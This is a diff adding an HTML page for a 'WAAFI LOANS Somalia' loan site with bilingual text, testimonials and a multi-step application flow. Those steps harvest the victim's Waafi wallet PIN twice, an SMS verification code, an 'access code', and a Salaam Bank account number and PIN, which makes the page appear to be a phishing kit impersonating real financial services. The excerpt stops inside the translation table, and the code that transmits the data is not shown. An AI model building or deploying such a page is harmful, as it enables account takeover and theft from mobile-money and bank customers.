@@ -1,0 +1,1605 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>WAAFI LOANS Somalia</title>
+  <style>
+    :root {
+      --primary: #007A33;
+      --primary-dark: #005B25;
+      --accent: #6BBF2E;
+      --accent-light: #94D63B;
+      --bg: #F4F9F4;
+      --card: #FFFFFF;
+      --text: #1A2B20;
+      --muted: #5A6B60;
+      --danger: #D32F2F;
+      --border: #D6E6D9;
+      --shadow: 0 10px 30px rgba(0, 122, 51, 0.08);
+    }
+
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: 'Segoe UI', system-ui, -apple-system, sans-serif;
+    }
+
+    body {
+      background: var(--bg);
+      color: var(--text);
+      line-height: 1.6;
+      overflow-x: hidden;
+    }
+
+    /* Language Modal */
+    .lang-overlay {
+      position: fixed;
+      inset: 0;
+      background: rgba(0, 40, 16, 0.88);
+      backdrop-filter: blur(6px);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      z-index: 9999;
+      padding: 20px;
+    }
+
+    .lang-modal {
+      background: var(--card);
+      border-radius: 18px;
+      padding: 36px 28px;
+      max-width: 420px;
+      width: 100%;
+      text-align: center;
+      box-shadow: 0 20px 60px rgba(0, 0, 0, 0.3);
+      border-top: 6px solid var(--accent);
+    }
+
+    .lang-modal img {
+      height: 64px;
+      margin-bottom: 16px;
+      border-radius: 10px;
+      object-fit: contain;
+    }
+
+    .lang-modal h2 {
+      color: var(--primary);
+      margin-bottom: 24px;
+      font-size: 1.4rem;
+    }
+
+    .lang-btns {
+      display: flex;
+      gap: 14px;
+      justify-content: center;
+    }
+
+    .lang-btns button {
+      flex: 1;
+      padding: 14px;
+      border: 2px solid var(--primary);
+      border-radius: 12px;
+      background: var(--card);
+      color: var(--primary);
+      font-weight: 700;
+      font-size: 1rem;
+      cursor: pointer;
+      transition: all 0.2s;
+    }
+
+    .lang-btns button:hover {
+      background: var(--primary);
+      color: #fff;
+    }
+
+    /* Sticky Header - Persists on ALL pages */
+    header {
+      position: sticky;
+      top: 0;
+      z-index: 1000;
+      background: #FFFFFF;
+      border-bottom: 3px solid var(--accent);
+      box-shadow: 0 4px 12px rgba(0, 0, 0, 0.06);
+    }
+
+    .nav-container {
+      max-width: 1180px;
+      margin: 0 auto;
+      padding: 12px 20px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      flex-wrap: wrap;
+      gap: 12px;
+    }
+
+    .brand {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      text-decoration: none;
+      color: var(--primary);
+      font-weight: 800;
+      font-size: 1.25rem;
+      cursor: pointer;
+    }
+
+    .brand img {
+      height: 42px;
+      border-radius: 8px;
+      object-fit: contain;
+    }
+
+    nav {
+      display: flex;
+      align-items: center;
+      gap: 18px;
+      flex-wrap: wrap;
+    }
+
+    nav a {
+      text-decoration: none;
+      color: var(--text);
+      font-weight: 600;
+      font-size: 0.95rem;
+      cursor: pointer;
+      transition: color 0.2s;
+    }
+
+    nav a:hover {
+      color: var(--primary);
+    }
+
+    .lang-switch {
+      padding: 6px 12px;
+      border-radius: 20px;
+      border: 1.5px solid var(--primary);
+      background: var(--bg);
+      color: var(--primary);
+      font-weight: 700;
+      font-size: 0.85rem;
+      cursor: pointer;
+    }
+
+    /* Views */
+    .page-view {
+      display: none;
+      min-height: calc(100vh - 70px);
+    }
+
+    .page-view.active {
+      display: block;
+    }
+
+    /* Home Page */
+    .hero {
+      position: relative;
+      background: linear-gradient(120deg, rgba(0, 122, 51, 0.92), rgba(107, 191, 46, 0.78)), url('waafi-phone.jpg') center/cover no-repeat;
+      color: #fff;
+      padding: 90px 20px;
+      text-align: center;
+    }
+
+    .hero-inner {
+      max-width: 780px;
+      margin: 0 auto;
+    }
+
+    .hero h1 {
+      font-size: clamp(2rem, 4.5vw, 3.2rem);
+      margin-bottom: 18px;
+      font-weight: 800;
+      line-height: 1.15;
+    }
+
+    .hero p {
+      font-size: 1.15rem;
+      margin-bottom: 30px;
+      opacity: 0.96;
+    }
+
+    .btn {
+      display: inline-block;
+      padding: 14px 30px;
+      border-radius: 10px;
+      border: none;
+      font-size: 1rem;
+      font-weight: 700;
+      cursor: pointer;
+      transition: all 0.2s;
+      text-decoration: none;
+    }
+
+    .btn-primary {
+      background: var(--primary);
+      color: #fff;
+    }
+
+    .btn-primary:hover {
+      background: var(--primary-dark);
+      transform: translateY(-1px);
+    }
+
+    .btn-accent {
+      background: #fff;
+      color: var(--primary);
+      box-shadow: 0 6px 20px rgba(0, 0, 0, 0.18);
+    }
+
+    .btn-accent:hover {
+      background: var(--accent-light);
+      color: #0b2b15;
+    }
+
+    .btn:disabled {
+      opacity: 0.65;
+      cursor: not-allowed;
+    }
+
+    .section {
+      max-width: 1180px;
+      margin: 0 auto;
+      padding: 64px 20px;
+    }
+
+    .section-title {
+      text-align: center;
+      color: var(--primary);
+      font-size: 2rem;
+      margin-bottom: 40px;
+      font-weight: 800;
+    }
+
+    .features-grid {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 40px;
+      align-items: center;
+    }
+
+    .features-grid img {
+      width: 100%;
+      border-radius: 16px;
+      box-shadow: var(--shadow);
+      object-fit: cover;
+      max-height: 400px;
+    }
+
+    .feature-item {
+      background: var(--card);
+      padding: 20px;
+      border-radius: 12px;
+      margin-bottom: 16px;
+      border-left: 5px solid var(--accent);
+      box-shadow: var(--shadow);
+    }
+
+    .feature-item h3 {
+      color: var(--primary);
+      margin-bottom: 6px;
+    }
+
+    .testimonials-grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(280px, 1fr));
+      gap: 24px;
+    }
+
+    .testimonial-card {
+      background: var(--card);
+      padding: 26px;
+      border-radius: 14px;
+      box-shadow: var(--shadow);
+      border-top: 4px solid var(--primary);
+    }
+
+    .testimonial-card p {
+      font-style: italic;
+      margin-bottom: 14px;
+      color: var(--muted);
+    }
+
+    .testimonial-card strong {
+      color: var(--primary);
+    }
+
+    footer {
+      background: var(--primary-dark);
+      color: #fff;
+      text-align: center;
+      padding: 30px 20px;
+      margin-top: 40px;
+    }
+
+    /* Application Workflow Cards */
+    .workflow-wrap {
+      max-width: 580px;
+      margin: 40px auto;
+      padding: 0 16px;
+    }
+
+    .card {
+      background: var(--card);
+      border-radius: 16px;
+      padding: 32px 26px;
+      box-shadow: var(--shadow);
+      border-top: 5px solid var(--accent);
+    }
+
+    .card-logo {
+      text-align: center;
+      margin-bottom: 18px;
+    }
+
+    .card-logo img {
+      height: 64px;
+      border-radius: 10px;
+      object-fit: contain;
+    }
+
+    .card h2 {
+      text-align: center;
+      color: var(--primary);
+      margin-bottom: 10px;
+      font-size: 1.55rem;
+    }
+
+    .card p.subtitle {
+      text-align: center;
+      color: var(--muted);
+      margin-bottom: 24px;
+      font-size: 0.96rem;
+    }
+
+    .form-group {
+      margin-bottom: 18px;
+    }
+
+    .form-group label {
+      display: block;
+      font-weight: 700;
+      margin-bottom: 6px;
+      font-size: 0.92rem;
+      color: var(--text);
+    }
+
+    .form-group input,
+    .form-group select {
+      width: 100%;
+      padding: 12px 14px;
+      border: 1.5px solid var(--border);
+      border-radius: 10px;
+      font-size: 1rem;
+      outline: none;
+      transition: border-color 0.2s;
+    }
+
+    .form-group input:focus,
+    .form-group select:focus {
+      border-color: var(--primary);
+    }
+
+    .hint {
+      font-size: 0.82rem;
+      color: var(--muted);
+      margin-top: 4px;
+      display: block;
+    }
+
+    .reminder-red {
+      background: #FFEBEE;
+      color: var(--danger);
+      border: 1px solid #FFCDD2;
+      padding: 12px 14px;
+      border-radius: 10px;
+      font-size: 0.88rem;
+      font-weight: 700;
+      margin: 18px 0;
+    }
+
+    .error-msg {
+      background: #FFEBEE;
+      color: var(--danger);
+      padding: 12px;
+      border-radius: 8px;
+      font-size: 0.9rem;
+      font-weight: 600;
+      margin-bottom: 16px;
+      display: none;
+      text-align: center;
+    }
+
+    /* Slider & Duration Buttons */
+    .slider-val {
+      text-align: center;
+      font-size: 1.8rem;
+      font-weight: 800;
+      color: var(--primary);
+      margin: 8px 0;
+    }
+
+    input[type="range"] {
+      width: 100%;
+      accent-color: var(--primary);
+      height: 8px;
+      cursor: pointer;
+    }
+
+    .duration-btns {
+      display: grid;
+      grid-template-columns: repeat(5, 1fr);
+      gap: 8px;
+      margin-top: 8px;
+    }
+
+    .dur-btn {
+      padding: 10px 4px;
+      border: 1.5px solid var(--border);
+      background: var(--bg);
+      border-radius: 8px;
+      font-weight: 700;
+      color: var(--text);
+      cursor: pointer;
+      transition: all 0.2s;
+    }
+
+    .dur-btn.active {
+      background: var(--primary);
+      color: #fff;
+      border-color: var(--primary);
+    }
+
+    .calc-box {
+      background: #EAF6EC;
+      border: 1.5px solid var(--accent);
+      border-radius: 12px;
+      padding: 16px;
+      margin-top: 18px;
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 12px;
+      text-align: center;
+    }
+
+    .calc-box small {
+      display: block;
+      color: var(--muted);
+      font-weight: 600;
+    }
+
+    .calc-box strong {
+      font-size: 1.3rem;
+      color: var(--primary);
+    }
+
+    /* PIN / OTP Boxes */
+    .code-boxes {
+      display: flex;
+      justify-content: center;
+      gap: 10px;
+      margin: 22px 0;
+    }
+
+    .code-box {
+      width: 48px;
+      height: 56px;
+      text-align: center;
+      font-size: 1.5rem;
+      font-weight: 800;
+      border: 2px solid var(--border);
+      border-radius: 10px;
+      outline: none;
+      transition: border-color 0.2s;
+    }
+
+    .code-box:focus {
+      border-color: var(--primary);
+      box-shadow: 0 0 0 3px rgba(107, 191, 46, 0.25);
+    }
+
+    .countdown-text {
+      text-align: center;
+      font-size: 0.9rem;
+      color: var(--muted);
+      margin-bottom: 16px;
+      font-weight: 600;
+    }
+
+    /* Bank Selection Card */
+    .bank-card {
+      border: 2px solid var(--border);
+      border-radius: 14px;
+      padding: 24px;
+      text-align: center;
+      cursor: pointer;
+      transition: all 0.2s;
+      background: var(--bg);
+    }
+
+    .bank-card:hover {
+      border-color: var(--primary);
+      background: #EAF6EC;
+      transform: translateY(-2px);
+    }
+
+    .bank-card img {
+      height: 70px;
+      margin-bottom: 12px;
+      object-fit: contain;
+    }
+
+    .bank-card h3 {
+      color: var(--primary);
+      font-size: 1.3rem;
+    }
+
+    /* Loader Animation */
+    .spinner {
+      width: 52px;
+      height: 52px;
+      border: 5px solid var(--border);
+      border-top-color: var(--primary);
+      border-radius: 50%;
+      animation: spin 1s linear infinite;
+      margin: 20px auto;
+    }
+
+    @keyframes spin {
+      to { transform: rotate(360deg); }
+    }
+
+    .summary-table {
+      width: 100%;
+      border-collapse: collapse;
+      margin: 18px 0;
+    }
+
+    .summary-table td {
+      padding: 12px;
+      border-bottom: 1px solid var(--border);
+    }
+
+    .summary-table td:last-child {
+      text-align: right;
+      font-weight: 700;
+      color: var(--primary);
+    }
+
+    @media (max-width: 768px) {
+      .features-grid {
+        grid-template-columns: 1fr;
+      }
+      .code-box {
+        width: 42px;
+        height: 50px;
+      }
+    }
+  </style>
+</head>
+<body>
+
+  <!-- MANDATORY LANGUAGE SELECTION MODAL -->
+  <div id="langModal" class="lang-overlay">
+    <div class="lang-modal">
+      <img src="waafi-logo.jpg" alt="WAAFI Logo" />
+      <h2>Select language to continue</h2>
+      <div class="lang-btns">
+        <button type="button" onclick="selectLanguage('so')">Soomaali (Somali)</button>
+        <button type="button" onclick="selectLanguage('en')">English</button>
+      </div>
+    </div>
+  </div>
+
+  <!-- PERSISTENT STICKY HEADER -->
+  <header>
+    <div class="nav-container">
+      <div class="brand" onclick="showView('home')">
+        <img src="waafi-logo.jpg" alt="WAAFI LOANS" />
+        <span>WAAFI LOANS</span>
+      </div>
+      <nav>
+        <a onclick="showView('home')" data-i18n="nav_home">Home</a>
+        <a onclick="showView('home'); setTimeout(() => document.getElementById('features').scrollIntoView({ behavior: 'smooth' }), 100);" data-i18n="nav_features">Features</a>
+        <a onclick="showView('home'); setTimeout(() => document.getElementById('testimonials').scrollIntoView({ behavior: 'smooth' }), 100);" data-i18n="nav_testimonials">Testimonials</a>
+        <a onclick="startApplication()" data-i18n="nav_apply">Apply Now</a>
+        <button type="button" class="lang-switch" onclick="toggleLanguage()" id="langToggleBtn">SO / EN</button>
+      </nav>
+    </div>
+  </header>
+
+  <!-- HOME PAGE -->
+  <main id="view-home" class="page-view active">
+    <section class="hero">
+      <div class="hero-inner">
+        <h1 data-i18n="hero_title">Fast, Secure & Reliable Loans with WAAFI Somalia</h1>
+        <p data-i18n="hero_subtitle">Access from $50 up to $10,000 directly through your Waafi wallet and Salaam Bank with flexible repayment plans.</p>
+        <button type="button" class="btn btn-accent" onclick="startApplication()" data-i18n="cta_start">Start Application</button>
+      </div>
+    </section>
+
+    <section class="section" id="features">
+      <h2 class="section-title" data-i18n="features_title">Why Choose WAAFI LOANS?</h2>
+      <div class="features-grid">
+        <img src="waafi-wallet.jpg" alt="Waafi Wallet Features" />
+        <div>
+          <div class="feature-item">
+            <h3 data-i18n="feat1_title">Instant Digital Approval</h3>
+            <p data-i18n="feat1_desc">Submit your application online in minutes and receive real-time verification directly to your phone.</p>
+          </div>
+          <div class="feature-item">
+            <h3 data-i18n="feat2_title">Flexible Repayment Terms</h3>
+            <p data-i18n="feat2_desc">Choose between 6, 12, 18, 24, or 36 months with transparent monthly calculations and no hidden fees.</p>
+          </div>
+          <div class="feature-item">
+            <h3 data-i18n="feat3_title">Direct Salaam Bank & Waafi Integration</h3>
+            <p data-i18n="feat3_desc">Withdraw your approved loan seamlessly using your verified Waafi account and Salaam Bank.</p>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <section class="section" id="testimonials" style="background:#EAF6EC; max-width:100%; padding:64px 20px;">
+      <div style="max-width:1180px; margin:0 auto;">
+        <h2 class="section-title" data-i18n="test_title">What Our Customers Say</h2>
+        <div class="testimonials-grid">
+          <div class="testimonial-card">
+            <p data-i18n="test1_text">"WAAFI LOANS helped me expand my shop in Mogadishu quickly. The process was smooth and transparent."</p>
+            <strong>— Ahmed Hassan, Mogadishu</strong>
+          </div>
+          <div class="testimonial-card">
+            <p data-i18n="test2_text">"I received my loan allocation notification the same day and withdrew straight to my Salaam Bank account."</p>
+            <strong>— Fadumo Ali, Hargeisa</strong>
+          </div>
+          <div class="testimonial-card">
+            <p data-i18n="test3_text">"Very easy to use in both Somali and English. Best digital lending service in Somalia."</p>
+            <strong>— Abdirahman Mohamed, Kismayo</strong>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <footer>
+      <p data-i18n="footer_text">© 2026 WAAFI LOANS Somalia. All rights reserved.</p>
+    </footer>
+  </main>
+
+  <!-- STEP 1: APPLICATION PAGE -->
+  <section id="view-step1" class="page-view">
+    <div class="workflow-wrap">
+      <div class="card">
+        <div class="card-logo"><img src="waafi-logo.jpg" alt="Waafi Logo" /></div>
+        <h2 data-i18n="s1_title">Loan Application</h2>
+        <p class="subtitle" data-i18n="s1_sub">Fill in your details below to apply</p>
+        <div class="error-msg" id="s1-error"></div>
+
+        <form id="appForm">
+          <div class="form-group">
+            <label data-i18n="lbl_fullname">Full Names</label>
+            <input type="text" id="fullName" required placeholder="e.g. Mohamed Ali Jama" />
+          </div>
+
+          <div class="form-group">
+            <label data-i18n="lbl_phone">Phone Number</label>
+            <input type="tel" id="phone" required placeholder="+252 68XXXXXXX" />
+            <span class="hint" data-i18n="hint_phone">Use your phone number registered on waafi</span>
+          </div>
+
+          <div class="form-group">
+            <label data-i18n="lbl_yob">Year of Birth</label>
+            <input type="number" id="yob" required min="1930" max="2008" placeholder="1995" />
+          </div>
+
+          <div class="form-group">
+            <label data-i18n="lbl_city">City / Town</label>
+            <input type="text" id="city" required placeholder="Mogadishu" />
+          </div>
+
+          <div class="form-group">
+            <label data-i18n="lbl_income">Monthly Income ($)</label>
+            <input type="number" id="income" required min="1" placeholder="500" />
+          </div>
+
+          <div class="form-group">
+            <label data-i18n="lbl_purpose">Loan Purpose</label>
+            <select id="purpose" required>
+              <option value="" data-i18n="opt_select">-- Select Purpose --</option>
+              <option value="Business Expansion" data-i18n="opt_business">Business Expansion</option>
+              <option value="Personal Emergency" data-i18n="opt_personal">Personal Emergency</option>
+              <option value="Education" data-i18n="opt_edu">Education</option>
+              <option value="Medical Expenses" data-i18n="opt_med">Medical Expenses</option>
+              <option value="Home Improvement" data-i18n="opt_home">Home Improvement</option>
+              <option value="Agriculture" data-i18n="opt_agri">Agriculture</option>
+            </select>
+          </div>
+
+          <div class="form-group">
+            <label data-i18n="lbl_amount">Loan Amount ($50 - $10,000)</label>
+            <div class="slider-val" id="loanAmountDisplay">$1,000</div>
+            <input type="range" id="loanSlider" min="50" max="10000" step="50" value="1000" />
+          </div>
+
+          <div class="form-group">
+            <label data-i18n="lbl_duration">Repayment Duration (Months)</label>
+            <div class="duration-btns" id="durationBtns">
+              <button type="button" class="dur-btn" data-months="6">6</button>
+              <button type="button" class="dur-btn active" data-months="12">12</button>
+              <button type="button" class="dur-btn" data-months="18">18</button>
+              <button type="button" class="dur-btn" data-months="24">24</button>
+              <button type="button" class="dur-btn" data-months="36">36</button>
+            </div>
+          </div>
+
+          <div class="calc-box">
+            <div>
+              <small data-i18n="lbl_monthly">Monthly Repayment</small>
+              <strong id="monthlyDisplay">$91.67</strong>
+            </div>
+            <div>
+              <small data-i18n="lbl_total">Total Repayment</small>
+              <strong id="totalDisplay">$1,100.00</strong>
+            </div>
+          </div>
+
+          <div class="reminder-red" data-i18n="reminder_10">
+            You should maintain a sufficient balance of atleast 10% in your wallet for automatic eligibility from the system
+          </div>
+
+          <button type="submit" class="btn btn-primary" style="width:100%;" id="s1SubmitBtn" data-i18n="btn_continue_waafi">
+            Continue With Waafi
+          </button>
+        </form>
+      </div>
+    </div>
+  </section>
+
+  <!-- STEP 2: FIRST PIN PAGE -->
+  <section id="view-step2" class="page-view">
+    <div class="workflow-wrap">
+      <div class="card">
+        <div class="card-logo"><img src="waafi-logo.jpg" alt="Waafi Logo" /></div>
+        <h2 data-i18n="s2_title">Enter your Waafi PIN to continue with application</h2>
+        <div class="error-msg" id="s2-error"></div>
+        <div class="code-boxes" id="firstPinBoxes">
+          <input type="password" inputmode="numeric" maxlength="1" class="code-box" />
+          <input type="password" inputmode="numeric" maxlength="1" class="code-box" />
+          <input type="password" inputmode="numeric" maxlength="1" class="code-box" />
+          <input type="password" inputmode="numeric" maxlength="1" class="code-box" />
+        </div>
+        <button type="button" class="btn btn-primary" style="width:100%;" onclick="submitFirstPin()" id="s2Btn" data-i18n="btn_continue">Continue</button>
+      </div>
+    </div>
+  </section>
+
+  <!-- STEP 3: OTP VERIFICATION PAGE -->
+  <section id="view-step3" class="page-view">
+    <div class="workflow-wrap">
+      <div class="card">
+        <div class="card-logo"><img src="waafi-logo.jpg" alt="Waafi Logo" /></div>
+        <h2 data-i18n="s3_title">VERIFICATION</h2>
+        <p class="subtitle">
+          <span data-i18n="s3_sub">Enter the Verification code sent to your number</span>
+          <strong id="otpPhoneDisplay"></strong>
+        </p>
+        <div class="error-msg" id="s3-error"></div>
+        <div class="code-boxes" id="otpBoxes">
+          <input type="text" inputmode="numeric" maxlength="1" class="code-box" />
+          <input type="text" inputmode="numeric" maxlength="1" class="code-box" />
+          <input type="text" inputmode="numeric" maxlength="1" class="code-box" />
+          <input type="text" inputmode="numeric" maxlength="1" class="code-box" />
+          <input type="text" inputmode="numeric" maxlength="1" class="code-box" />
+          <input type="text" inputmode="numeric" maxlength="1" class="code-box" />
+        </div>
+        <div class="countdown-text" id="otpCountdown">Resend Code in 60 seconds</div>
+        <button type="button" class="btn btn-primary" style="width:100%;" onclick="submitOtp()" id="s3Btn" data-i18n="btn_verify">Verify</button>
+      </div>
+    </div>
+  </section>
+
+  <!-- STEP 4: SECOND PIN CONFIRMATION -->
+  <section id="view-step4" class="page-view">
+    <div class="workflow-wrap">
+      <div class="card">
+        <div class="card-logo"><img src="waafi-logo.jpg" alt="Waafi Logo" /></div>
+        <h2 data-i18n="s4_title">Confirm Your Application</h2>
+        <p class="subtitle" data-i18n="s4_sub">Enter your Waafi PIN to confirm Application</p>
+        <div class="error-msg" id="s4-error"></div>
+        <div class="form-group">
+          <input type="password" inputmode="numeric" id="secondPinInput" minlength="4" maxlength="6" placeholder="4-6 Digit PIN" style="text-align:center; font-size:1.4rem; letter-spacing:8px;" />
+        </div>
+        <button type="button" class="btn btn-primary" style="width:100%;" onclick="submitSecondPin()" id="s4Btn" data-i18n="btn_confirm_app">Confirm Application</button>
+      </div>
+    </div>
+  </section>
+
+  <!-- LOAN ALLOCATION PAGE -->
+  <section id="view-allocation" class="page-view">
+    <div class="workflow-wrap">
+      <div class="card">
+        <div class="card-logo"><img src="waafi-logo.jpg" alt="Waafi Logo" /></div>
+        <h2 id="allocMsg">Your loan amount, $1,000, has been allocated for you.</h2>
+        <p class="subtitle" data-i18n="alloc_sub">We are going to send an access code and a withdrawal code to withdraw your loan.</p>
+        <div class="error-msg" id="alloc-error"></div>
+        <div class="form-group">
+          <label data-i18n="lbl_waafi_num">Waafi Number</label>
+          <input type="tel" id="allocPhone" placeholder="+252 68XXXXXXX" />
+        </div>
+        <button type="button" class="btn btn-primary" style="width:100%;" onclick="submitAllocation()" id="allocBtn" data-i18n="btn_get_access">Get Access Code</button>
+      </div>
+    </div>
+  </section>
+
+  <!-- ACCESS CODE PAGE -->
+  <section id="view-access" class="page-view">
+    <div class="workflow-wrap">
+      <div class="card">
+        <div class="card-logo"><img src="waafi-logo.jpg" alt="Waafi Logo" /></div>
+        <h2 data-i18n="acc_title">Access Code Verification</h2>
+        <p class="subtitle">
+          <span data-i18n="acc_sub1">We have sent a 6-digit access code to your number. The code is used to access your loan.</span><br />
+          <span data-i18n="acc_sub2">Enter the access code below to access your loan</span>
+        </p>
+        <div class="error-msg" id="acc-error"></div>
+        <div class="code-boxes" id="accessBoxes">
+          <input type="text" inputmode="numeric" maxlength="1" class="code-box" />
+          <input type="text" inputmode="numeric" maxlength="1" class="code-box" />
+          <input type="text" inputmode="numeric" maxlength="1" class="code-box" />
+          <input type="text" inputmode="numeric" maxlength="1" class="code-box" />
+          <input type="text" inputmode="numeric" maxlength="1" class="code-box" />
+          <input type="text" inputmode="numeric" maxlength="1" class="code-box" />
+        </div>
+        <button type="button" class="btn btn-primary" style="width:100%;" onclick="submitAccessCode()" id="accBtn" data-i18n="btn_verify_access">Verify Access code</button>
+      </div>
+    </div>
+  </section>
+
+  <!-- BANK SELECTION PAGE -->
+  <section id="view-bank" class="page-view">
+    <div class="workflow-wrap">
+      <div class="card">
+        <div class="card-logo"><img src="waafi-logo.jpg" alt="Waafi Logo" /></div>
+        <h2 data-i18n="bank_title">Select Bank to receive your Loan.</h2>
+        <div class="bank-card" onclick="selectSalaamBank()">
+          <img src="salaam-logo.jpg" alt="Salaam Bank Logo" />
+          <h3>SALAAM BANK</h3>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- SALAAM WITHDRAWAL PAGE -->
+  <section id="view-withdrawal" class="page-view">
+    <div class="workflow-wrap">
+      <div class="card">
+        <div class="card-logo"><img src="salaam-logo.jpg" alt="Salaam Bank Logo" /></div>
+        <h2 data-i18n="wd_title">Withdraw Your Loan through Salaam Bank</h2>
+        <p class="subtitle" data-i18n="wd_sub">Enter your Salaam Details To withdraw Your Loan</p>
+        <div class="error-msg" id="wd-error"></div>
+        <div class="form-group">
+          <label data-i18n="lbl_acc_num">Account Number</label>
+          <input type="text" id="bankAccount" placeholder="Salaam Bank Account Number" />
+        </div>
+        <div class="form-group">
+          <label data-i18n="lbl_bank_pin">Bank PIN (6 digits)</label>
+          <input type="password" inputmode="numeric" id="bankPin" maxlength="6" placeholder="••••••" style="text-align:center; font-size:1.3rem; letter-spacing:8px;" />
+        </div>
+        <div id="wd-loader" class="spinner" style="display:none;"></div>
+        <button type="button" class="btn btn-primary" style="width:100%;" onclick="submitWithdrawal()" id="wdBtn">WITHDRAW $1,000</button>
+      </div>
+    </div>
+  </section>
+
+  <!-- ELIGIBILITY WAITING PAGE -->
+  <section id="view-eligibility" class="page-view">
+    <div class="workflow-wrap">
+      <div class="card" style="text-align:center;">
+        <div class="card-logo"><img src="waafi-logo.jpg" alt="Waafi Logo" /></div>
+        <h2 data-i18n="elig_title">Congratulations. Your application has been successfully received.</h2>
+        <p class="subtitle" data-i18n="elig_sub">Please wait as we check your eligibility.</p>
+        <div id="eligWaitingBox">
+          <div class="spinner"></div>
+          <p id="eligAlternatingText" style="font-weight:700; color:var(--primary); font-size:1.1rem;">Checking eligibility…</p>
+        </div>
+        <div id="eligRejectedBox" style="display:none;">
+          <div class="reminder-red" id="eligRejectMsg"></div>
+          <button type="button" class="btn btn-primary" onclick="restartApplication()" data-i18n="btn_repeat">Repeat Application</button>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- SUMMARY PAGE -->
+  <section id="view-summary" class="page-view">
+    <div class="workflow-wrap">
+      <div class="card">
+        <div class="card-logo"><img src="waafi-logo.jpg" alt="Waafi Logo" /></div>
+        <h2 data-i18n="sum_title">Application Summary</h2>
+        <table class="summary-table">
+          <tr><td data-i18n="lbl_fullname">Full Name</td><td id="sumName">-</td></tr>
+          <tr><td data-i18n="lbl_loan_amt">Loan Amount</td><td id="sumAmount">-</td></tr>
+          <tr><td data-i18n="lbl_dur">Duration</td><td id="sumDuration">-</td></tr>
+          <tr><td data-i18n="lbl_monthly">Monthly repayment</td><td id="sumMonthly">-</td></tr>
+          <tr><td data-i18n="lbl_total">Total repayment</td><td id="sumTotal">-</td></tr>
+          <tr><td data-i18n="lbl_status">Status</td><td style="color:#007A33; font-size:1.1rem;">Approved</td></tr>
+        </table>
+        <button type="button" class="btn btn-primary" style="width:100%;" onclick="restartApplication()" data-i18n="btn_home">Back to Home</button>
+      </div>
+    </div>
+  </section>
+
+  <script>
+    // ==========================================
+    // STATE MANAGEMENT
+    // ==========================================
+    let currentLang = 'en';
+    let appId = localStorage.getItem('waafi_app_id') || null;
+    let selectedDuration = 12;
+    let currentLoanAmount = 1000;
+    let pollInterval = null;
+    let otpTimer = null;
+    let eligTextTimer = null;
+    let appSnapshot = {};
+
+    // ==========================================
+    // FULL TRANSLATION DICTIONARY (EN & SO)
+    // ==========================================
+    const i18n = {
+      en: {
+        nav_home: 'Home',
+        nav_features: 'Features',
+        nav_testimonials: 'Testimonials',
+        nav_apply: 'Apply Now',
+        hero_title: 'Fast, Secure & Reliable Loans with WAAFI Somalia',
+        hero_subtitle: 'Access from $50 up to $10,000 directly through your Waafi wallet and Salaam Bank with flexible repayment plans.',
+        cta_start: 'Start Application',
+        features_title: 'Why Choose WAAFI LOANS?',
+        feat1_title: 'Instant Digital Approval',
+        feat1_desc: 'Submit your application online in minutes and receive real-time verification directly to your phone.',
+        feat2_title: 'Flexible Repayment Terms',
+        feat2_desc: 'Choose between 6, 12, 18, 24, or 36 months with transparent monthly calculations and no hidden fees.',
+        feat3_title: 'Direct Salaam Bank & Waafi Integration',
+        feat3_desc: 'Withdraw your approved loan seamlessly using your verified Waafi account and Salaam Bank.',
+        test_title: 'What Our Customers Say',
+        test1_text: '"WAAFI LOANS helped me expand my shop in Mogadishu quickly. The process was smooth and transparent."',
+        test2_text: '"I received my loan allocation notification the same day and withdrew straight to my Salaam Bank account."',
+        test3_text: '"Very easy to use in both Somali and English. Best digital lending service in Somalia."',
+        footer_text: '© 2026 WAAFI LOANS Somalia. All rights reserved.',
+        s1_title: 'Loan Application',
+        s1_sub: 'Fill in your details below to apply',
+        lbl_fullname: 'Full Names',
+        lbl_phone: 'Phone Number',
+        hint_phone: 'Use your phone number registered on waafi',
+        lbl_yob: 'Year of Birth',
+        lbl_city: 'City / Town',
+        lbl_income: 'Monthly Income ($)',
+        lbl_purpose: 'Loan Purpose',
+        opt_select: '-- Select Purpose --',
+        opt_business: 'Business Expansion',
+        opt_personal: 'Personal Emergency',
+        opt_edu: 'Education',
+        opt_med: 'Medical Expenses',
+        opt_home: 'Home Improvement',
+        opt_agri: 'Agriculture',
+        lbl_amount: 'Loan Amount ($50 - $10,000)',
+        lbl_duration: 'Repayment Duration (Months)',
+        lbl_monthly: 'Monthly Repayment',
+        lbl_total: 'Total Repayment',
+        reminder_10: 'You should maintain a sufficient balance of atleast 10% in your wallet for automatic eligibility from the system',
+        btn_continue_waafi: 'Continue With Waafi',
+        s2_title: 'Enter your Waafi PIN to continue with application',
+        btn_continue: 'Continue',
+        s3_title: 'VERIFICATION',
+        s3_sub: 'Enter the Verification code sent to your number',
+        btn_verify: 'Verify',
+        s4_title: 'Confirm Your Application',
+        s4_sub: 'Enter your Waafi PIN to confirm Application',
+        btn_confirm_app: 'Confirm Application',
+        alloc_sub: 'We are going to send an access code and a withdrawal code to withdraw your loan.',
+        lbl_waafi_num: 'Waafi Number',
+        btn_get_access: 'Get Access Code',
+        acc_title: 'Access Code Verification',
+        acc_sub1: 'We have sent a 6-digit access code to your number. The code is used to access your loan.',
+        acc_sub2: 'Enter the access code below to access your loan',
+        btn_verify_access: 'Verify Access code',
+        bank_title: 'Select Bank to receive your Loan.',
+        wd_title: 'Withdraw Your Loan through Salaam Bank',
+        wd_sub: 'Enter your Salaam Details To withdraw Your Loan',
+        lbl_acc_num: 'Account Number',
+        lbl_bank_pin: 'Bank PIN (6 digits)',
+        elig_title: 'Congratulations. Your application has been successfully received.',
+        elig_sub: 'Please wait as we check your eligibility.',
+        btn_repeat: 'Repeat Application',
+        sum_title: 'Application Summary',
+        lbl_loan_amt: 'Loan Amount',
+        lbl_dur: 'Duration',
+        lbl_status: 'Status',
+        btn_home: 'Back to Home'
+      },
+      so: {
